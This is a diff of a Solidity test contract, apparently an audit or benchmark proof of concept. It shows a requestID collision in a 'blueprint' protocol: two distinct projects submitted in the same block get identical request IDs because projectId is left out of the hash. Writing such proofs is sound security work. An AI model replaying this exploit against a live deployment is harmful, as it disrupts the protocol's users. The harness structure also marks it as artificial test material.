@@ -1,54 +1,36 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_185_L12_r2 is ExhibitHarness {
-    uint256 internal constant SIGNER_PK = 0xA11CE;
-    address internal constant RELAYER = address(0xBADD);
-
-    string internal RECPARAM = "eyJ0eXBlIjoiREEiLCJsYXRlbmN5Ijo1fQ==";
-    string internal URL = "https://app.crestal.network";
-
-    bytes32 internal pidA;
-    bytes32 internal pidB;
-
-    function signProposal(bytes32 pid) private view returns (bytes memory) {
-        bytes32 digest = blueprint.getRequestProposalDigest(pid, RECPARAM, URL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(SIGNER_PK, digest);
-        return abi.encodePacked(r, s, v);
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_specific_timing", 1);
 
-        address signer = vm.addr(SIGNER_PK);
-        pidA = bytes32(uint256(0x1111));
-        pidB = bytes32(uint256(0x2222));
+        address attacker = address(0xBEEF);
+        _attacker(attacker);
 
-        _victim(signer);
-        _attacker(RELAYER);
-        _protocol(address(blueprint));
+        bytes32 pid1 = keccak256("collision-project-1");
+        bytes32 pid2 = keccak256("collision-project-2");
+        string memory rec = "eyJ0eXBlIjoiREEifQ==";
+        string memory url = "https://example.com";
 
-        bytes memory sigA = signProposal(pidA);
-        bytes memory sigB = signProposal(pidB);
-
-        // Relayer bundles both signed requests into the same block (identical block.timestamp).
-        // The requestID hash uses block.timestamp as salt and omits projectId, so two distinct
-        // projects from the same signer with the same recParam collide.
-        vm.startPrank(RELAYER);
-        bytes32 ridA = blueprint.createProjectIDAndProposalRequestWithSig(pidA, RECPARAM, URL, sigA);
-        bytes32 ridB = blueprint.createProjectIDAndProposalRequestWithSig(pidB, RECPARAM, URL, sigB);
+        // Two distinct projects, same user, same base64RecParam, same block.timestamp.
+        // proposalRequest() derives requestID from (timestamp, user, base64RecParam, chainid)
+        // and omits projectId, so the two requests collide.
+        vm.startPrank(attacker);
+        bytes32 r1 = blueprint.createProjectIDAndProposalRequest(pid1, rec, url);
+        bytes32 r2 = blueprint.createProjectIDAndProposalRequest(pid2, rec, url);
         vm.stopPrank();
 
-        // Harmful outcome: identical requestID issued twice in the same block.
-        assertTrue(ridA == ridB, "requestIDs did not collide");
+        assertEq(r1, r2, "requestID did not collide across projects");
 
-        // Both distinct projects now share the same requestProposalID and the signer's
-        // latestProposalRequestID was silently overwritten: the backend cannot distinguish
-        // the two requests.
-        (, bytes32 reqA,) = blueprint.getProjectInfo(pidA);
-        (, bytes32 reqB,) = blueprint.getProjectInfo(pidB);
-        assertTrue(reqA == ridA && reqB == ridA, "projects do not share colliding requestID");
-        assertTrue(blueprint.getLatestProposalRequestID(signer) == ridA, "latest requestID not overwritten");
+        // Both projects now reference the same requestID; backend cannot distinguish them.
+        (, bytes32 stored1,) = blueprint.getProjectInfo(pid1);
+        (, bytes32 stored2,) = blueprint.getProjectInfo(pid2);
+        assertEq(stored1, stored2, "projects do not share the colliding requestID");
+        assertEq(blueprint.getLatestProposalRequestID(attacker), r2, "latest request not overwritten");
     }
 }
+
